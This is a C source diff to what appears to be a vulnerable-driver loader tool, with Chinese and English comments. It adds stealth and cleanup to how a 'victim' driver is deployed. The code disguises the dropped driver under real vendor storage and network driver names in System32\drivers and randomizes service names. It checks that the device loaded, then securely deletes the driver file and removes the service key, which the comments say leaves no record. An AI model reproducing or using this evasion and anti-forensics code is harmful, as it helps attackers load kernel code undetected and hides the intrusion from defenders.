@@ -167,6 +167,208 @@ LPWSTR VppBuildDriverName(
     return lpFileName;
 }
 
+static WCHAR g_VictimServiceName[64] = { 0 };
+static WCHAR g_VictimFilePath[MAX_PATH * 2] = { 0 };
+static WCHAR g_VictimDirectory[MAX_PATH * 2] = { 0 };
+// 实际落盘用的文件名（含 .sys）。VpQueryInformation 按它到已加载模块表里查布局，
+// 不能再假设文件名等于设备名。
+static WCHAR g_VictimBaseName[64] = { 0 };
+
+/*
+* 伪装文件名池
+*
+* 用正常机器上常见的厂商存储/网络驱动名，配合 System32\drivers 目录，模块表
+* 里的 FullPathName 就与一套正常驱动完全一致。候选名必须同时满足：
+*   1) System32\drivers\<name>.sys 不存在（绝不覆盖系统文件）；
+*   2) Services\<name> 不存在（避免顶掉真实服务键）。
+* 两个条件任一不满足就换下一个。
+*/
+static LPCWSTR g_VictimDisguiseNames[] = {
+    L"nvraid",
+    L"nvstor",
+    L"nvstor64",
+    L"amdsata",
+    L"amdxata",
+    L"iastoravc",
+    L"iastorvd",
+    L"megasr",
+    L"lsi_sas3i",
+    L"bxvbda",
+    L"bxvbdx",
+    L"e1d68x64",
+    L"rt640x64",
+};
+
+static BOOL VppServiceExists(
+    _In_ LPCWSTR ServiceName
+)
+{
+    WCHAR szKey[MAX_PATH];
+    UNICODE_STRING usKey;
+    OBJECT_ATTRIBUTES oa;
+    HANDLE hKey = NULL;
+    NTSTATUS ntStatus;
+
+    if (FAILED(StringCchPrintfW(szKey,
+        RTL_NUMBER_OF(szKey),
+        L"\\Registry\\Machine\\System\\CurrentControlSet\\Services\\%ws",
+        ServiceName)))
+    {
+        // 拼不出来就按「已存在」处理，跳过这个候选，避免误删真实服务键。
+        return TRUE;
+    }
+
+    RtlInitUnicodeString(&usKey, szKey);
+    InitializeObjectAttributes(&oa, &usKey, OBJ_CASE_INSENSITIVE, NULL, NULL);
+
+    ntStatus = NtOpenKey(&hKey, KEY_QUERY_VALUE, &oa);
+    if (NT_SUCCESS(ntStatus)) {
+        NtClose(hKey);
+        return TRUE;
+    }
+
+    // 只有明确的「不存在」才算空闲；其它失败（拒绝访问等）一律保守跳过。
+    return (ntStatus != STATUS_OBJECT_NAME_NOT_FOUND &&
+        ntStatus != STATUS_OBJECT_PATH_NOT_FOUND);
+}
+
+/*
+* VppBuildVictimPath
+*
+* Purpose:
+*
+* Build a random %TEMP% subdirectory with the canonical victim file name.
+*
+* The file name cannot be randomized: the loaded module list reports the file
+* name, and the victim layout lookup (VpQueryInformation) resolves it by name.
+* A random directory keeps the path per-run unique without breaking that.
+*
+*/
+static BOOL VppBuildVictimPath(
+    _In_ LPCWSTR VictimName,
+    _Out_writes_(cchBuffer) LPWSTR Buffer,
+    _In_ SIZE_T cchBuffer
+)
+{
+    WCHAR szDrivers[MAX_PATH * 2];
+    WCHAR szName[80];
+    WCHAR szCandidate[MAX_PATH * 2];
+    UCHAR randomBytes[4] = { 0 };
+    ULONG i, start = 0;
+
+    if (Buffer == NULL || cchBuffer == 0)
+        return FALSE;
+
+    Buffer[0] = 0;
+
+    if (!supGenRandom(randomBytes, sizeof(randomBytes)))
+        RtlZeroMemory(randomBytes, sizeof(randomBytes));
+
+    start = randomBytes[0] % RTL_NUMBER_OF(g_VictimDisguiseNames);
+
+    if (SUCCEEDED(StringCchPrintfW(szDrivers,
+        RTL_NUMBER_OF(szDrivers),
+        L"%ws\\system32\\drivers\\",
+        USER_SHARED_DATA->NtSystemRoot)))
+    {
+        //
+        // 首选 System32\drivers：模块表里的路径与一套正常驱动完全一致，
+        // 不再出现「%TEMP% 下的随机 .sys」这种一眼假的组合。
+        //
+        for (i = 0; i < RTL_NUMBER_OF(g_VictimDisguiseNames); ++i) {
+
+            LPCWSTR baseName =
+                g_VictimDisguiseNames[(start + i) % RTL_NUMBER_OF(g_VictimDisguiseNames)];
+
+            if (FAILED(StringCchPrintfW(szName,
+                RTL_NUMBER_OF(szName),
+                L"%ws.sys",
+                baseName)))
+            {
+                continue;
+            }
+
+            if (FAILED(StringCchPrintfW(szCandidate,
+                RTL_NUMBER_OF(szCandidate),
+                L"%ws%ws",
+                szDrivers,
+                szName)))
+            {
+                continue;
+            }
+
+            // 绝不覆盖已经存在的系统驱动文件。
+            if (GetFileAttributesW(szCandidate) != INVALID_FILE_ATTRIBUTES)
+                continue;
+
+            // 也不顶掉同名服务键。
+            if (VppServiceExists(baseName))
+                continue;
+
+            if (FAILED(StringCchCopyW(Buffer, cchBuffer, szCandidate)))
+                continue;
+
+            StringCchCopyW(g_VictimBaseName,
+                RTL_NUMBER_OF(g_VictimBaseName),
+                szName);
+
+            // 服务名与文件名一致：加载后 Services 里看到的就是这套驱动自己的服务。
+            StringCchCopyW(g_VictimServiceName,
+                RTL_NUMBER_OF(g_VictimServiceName),
+                baseName);
+
+            g_VictimDirectory[0] = 0;
+            return TRUE;
+        }
+    }
+
+    //
+    // 兜底：%TEMP% 随机目录。文件名仍是正常驱动名 + 随机后缀，保证不撞名。
+    //
+    if (FAILED(StringCchPrintfW(szName,
+        RTL_NUMBER_OF(szName),
+        L"%ws%02X%02X.sys",
+        g_VictimDisguiseNames[start],
+        randomBytes[2],
+        randomBytes[3])))
+    {
+        if (FAILED(StringCchPrintfW(szName,
+            RTL_NUMBER_OF(szName),
+            L"%ws.sys",
+            VictimName)))
+        {
+            return FALSE;
+        }
+    }
+
+    {
+        WCHAR szDir[MAX_PATH * 2];
+
+        if (!supBuildRandomTempFile(L"", szDir, RTL_NUMBER_OF(szDir)))
+            return FALSE;
+
+        SetLastError(ERROR_SUCCESS);
+        if (!CreateDirectoryW(szDir, NULL) && GetLastError() != ERROR_ALREADY_EXISTS)
+            return FALSE;
+
+        if (FAILED(StringCchPrintfW(Buffer,
+            cchBuffer,
+            L"%ws\\%ws",
+            szDir,
+            szName)))
+        {
+            RemoveDirectoryW(szDir);
+            Buffer[0] = 0;
+            return FALSE;
+        }
+
+        StringCchCopyW(g_VictimDirectory, RTL_NUMBER_OF(g_VictimDirectory), szDir);
+    }
+
+    StringCchCopyW(g_VictimBaseName, RTL_NUMBER_OF(g_VictimBaseName), szName);
+    return TRUE;
+}
+
 /*
 * VpCreateCallback
 *
@@ -191,6 +393,7 @@ BOOL VpCreateCallback(
     PBYTE  drvBuffer = NULL;
     ULONG  resourceSize = 0;
     LPWSTR driverFileName = NULL;
+    LPWSTR driverFixedPath = NULL;
     HANDLE deviceHandle = NULL;
 
     if (VictimHandle)
@@ -198,8 +401,27 @@ BOOL VpCreateCallback(
     if (VictimImage)
         *VictimImage = NULL;
 
-    driverFileName = VppBuildDriverName(Name);
-    if (driverFileName) {
+    //
+    // 落盘路径与文件名的选择见 VppBuildVictimPath：优先 System32\drivers 下的
+    // 伪装名，失败再退回 %TEMP% 随机目录。这里只保证路径可用。
+    //
+    if (g_VictimFilePath[0] == 0)
+        VppBuildVictimPath(Name, g_VictimFilePath, RTL_NUMBER_OF(g_VictimFilePath));
+
+    if (g_VictimServiceName[0] == 0)
+        supRandomHexName(L"v", g_VictimServiceName, RTL_NUMBER_OF(g_VictimServiceName));
+
+    driverFileName = g_VictimFilePath;
+    driverFixedPath = VppBuildDriverName(Name);
+
+    if (driverFileName[0] == 0 || driverFixedPath == NULL) {
+        SetLastError(ERROR_PATH_NOT_FOUND);
+        if (driverFixedPath)
+            supHeapFree(driverFixedPath);
+        return FALSE;
+    }
+
+    if (driverFileName[0] && driverFixedPath) {
 
         do {
 
@@ -211,12 +433,28 @@ BOOL VpCreateCallback(
                 supPrintfEvent(kduEventError,
                     "[!] Attempt to unload %ws\r\n", Name);
 
-                ntStatus = VppLoadUnloadDriver(Name,
-                    driverFileName,
+                // 已存在的实例通常来自真实 Process Explorer（服务名 = 设备名）；
+                // 先按规范名卸载，找不到再试本次的伪装服务名。
+                ntStatus = VppLoadUnloadDriver(
+                    Name,
+                    driverFixedPath,
                     FALSE,
                     TRUE,
                     NULL,
                     NULL);
+
+                if (!NT_SUCCESS(ntStatus) &&
+                    g_VictimServiceName[0] != 0 &&
+                    _strcmpi(g_VictimServiceName, Name) != 0)
+                {
+                    ntStatus = VppLoadUnloadDriver(
+                        g_VictimServiceName,
+                        driverFixedPath,
+                        FALSE,
+                        TRUE,
+                        NULL,
+                        NULL);
+                }
 
                 if (!NT_SUCCESS(ntStatus)) 
                 {
@@ -291,41 +529,122 @@ BOOL VpCreateCallback(
                 break;
             }
 
-            ntStatus = VppLoadUnloadDriver(Name,
+            //
+            // Load with the randomized service name first. Some victim drivers
+            // resolve their device/registry by their original service name, so
+            // treat a failed device open the same as a failed load and retry
+            // with the canonical name.
+            //
+            ntStatus = VppLoadUnloadDriver(
+                (g_VictimServiceName[0] != 0) ? g_VictimServiceName : Name,
                 driverFileName,
                 TRUE,
                 FALSE,
                 Callback,
                 CallbackParam);
 
+            //
+            // The queue never asks for a handle here, so verify the load by the
+            // device object instead: a driver that failed its DriverEntry can
+            // still report a successful NtLoadDriver on some builds.
+            //
+            if (NT_SUCCESS(ntStatus) && !supIsObjectExists((LPWSTR)L"\\Device", Name)) {
+
+                supPrintfEvent(kduEventError,
+                    "[!] Victim loaded but its device is missing\r\n");
+
+                ntStatus = STATUS_UNSUCCESSFUL;
+            }
+
+            if (NT_SUCCESS(ntStatus) && VictimHandle) {
+                deviceHandle = NULL;
+                ntStatus = supOpenDriver(Name, DesiredAccess, &deviceHandle);
+            }
+
+            if (!NT_SUCCESS(ntStatus) &&
+                g_VictimServiceName[0] != 0 &&
+                _strcmpi(g_VictimServiceName, Name) != 0)
+            {
+                //
+                // Drop the randomized instance before retrying.
+                //
+                VppLoadUnloadDriver(g_VictimServiceName,
+                    driverFileName,
+                    FALSE,
+                    TRUE,
+                    NULL,
+                    NULL);
+
+                StringCchCopyW(g_VictimServiceName,
+                    RTL_NUMBER_OF(g_VictimServiceName),
+                    Name);
+
+                ntStatus = VppLoadUnloadDriver(Name,
+                    driverFileName,
+                    TRUE,
+                    FALSE,
+                    Callback,
+                    CallbackParam);
+
+                if (NT_SUCCESS(ntStatus) && VictimHandle) {
+                    deviceHandle = NULL;
+                    ntStatus = supOpenDriver(Name, DesiredAccess, &deviceHandle);
+                }
+            }
+
             if (NT_SUCCESS(ntStatus)) {
 
                 SetLastError(ERROR_SUCCESS);
 
-                if (VictimHandle) {
-
-                    ntStatus = supOpenDriver(Name, DesiredAccess, &deviceHandle);
-                    if (NT_SUCCESS(ntStatus)) {
-                        *VictimHandle = deviceHandle;
-                    }
-                    else {
-                        SetLastError(RtlNtStatusToDosError(ntStatus));
-                    }
-                }
+                if (VictimHandle)
+                    *VictimHandle = deviceHandle;
 
                 bResult = TRUE;
 
             }
             else {
+
+                if (deviceHandle) {
+                    NtClose(deviceHandle);
+                    deviceHandle = NULL;
+                }
+
                 SetLastError(RtlNtStatusToDosError(ntStatus));
             }
 
         } while (FALSE);
 
-        supHeapFree(driverFileName);
+        supHeapFree(driverFixedPath);
     }
 
     return bResult;
+}
+
+/*
+* VppRemoveServiceKey
+*
+* Purpose:
+*
+* Remove the service key for the given name. supUnloadDriver only drops it when
+* the unload succeeds; a stale key is exactly the kind of record we cannot leave.
+*
+*/
+static VOID VppRemoveServiceKey(
+    _In_ LPCWSTR ServiceName
+)
+{
+    WCHAR szKey[MAX_PATH + 64];
+
+    if (ServiceName == NULL || ServiceName[0] == 0)
+        return;
+
+    if (SUCCEEDED(StringCchPrintfW(szKey,
+        RTL_NUMBER_OF(szKey),
+        L"System\\CurrentControlSet\\Services\\%ws",
+        ServiceName)))
+    {
+        supRegDeleteKeyTree(HKEY_LOCAL_MACHINE, szKey);
+    }
 }
 
 /*
@@ -342,11 +661,38 @@ BOOL VpReleaseCallback(
 {
     BOOL bResult = FALSE;
 
-    LPWSTR driverFileName = VppBuildDriverName(Name);
-    if (driverFileName) {
-        bResult = NT_SUCCESS(VppLoadUnloadDriver(Name, driverFileName, FALSE, TRUE, NULL, NULL));
-        DeleteFile(driverFileName);
-        supHeapFree(driverFileName);
+    if (g_VictimServiceName[0] != 0 && g_VictimFilePath[0] != 0) {
+
+        bResult = NT_SUCCESS(VppLoadUnloadDriver(g_VictimServiceName,
+            g_VictimFilePath,
+            FALSE,
+            TRUE,
+            NULL,
+            NULL));
+
+        VppRemoveServiceKey(g_VictimServiceName);
+
+        supSecurelyDeleteFile(g_VictimFilePath);
+
+        if (g_VictimDirectory[0] != 0)
+            RemoveDirectoryW(g_VictimDirectory);
+
+        RtlSecureZeroMemory(g_VictimServiceName, sizeof(g_VictimServiceName));
+        RtlSecureZeroMemory(g_VictimFilePath, sizeof(g_VictimFilePath));
+        RtlSecureZeroMemory(g_VictimDirectory, sizeof(g_VictimDirectory));
+        RtlSecureZeroMemory(g_VictimBaseName, sizeof(g_VictimBaseName));
+
+    }
+    else {
+
+        LPWSTR driverFileName = VppBuildDriverName(Name);
+        if (driverFileName) {
+            bResult = NT_SUCCESS(VppLoadUnloadDriver(Name, driverFileName, FALSE, TRUE, NULL, NULL));
+            VppRemoveServiceKey(Name);
+            supSecurelyDeleteFile(driverFileName);
+            supHeapFree(driverFileName);
+        }
+
     }
 
     return bResult;
@@ -673,7 +1019,11 @@ BOOL VpQueryInformation(
 
                 WCHAR szTargetDriver[MAX_PATH];
 
-                StringCchPrintf(szTargetDriver, MAX_PATH, L"%ws.sys", Context->Name);
+                // 文件名已经随机化（伪装成正常驱动），不能再按设备名拼 *.sys。
+                if (g_VictimBaseName[0] != 0)
+                    StringCchCopyW(szTargetDriver, MAX_PATH, g_VictimBaseName);
+                else
+                    StringCchPrintf(szTargetDriver, MAX_PATH, L"%ws.sys", Context->Name);
                 RtlInitUnicodeString(&driverNameUs, szTargetDriver);
 
                 driverNameAs.Buffer = NULL;
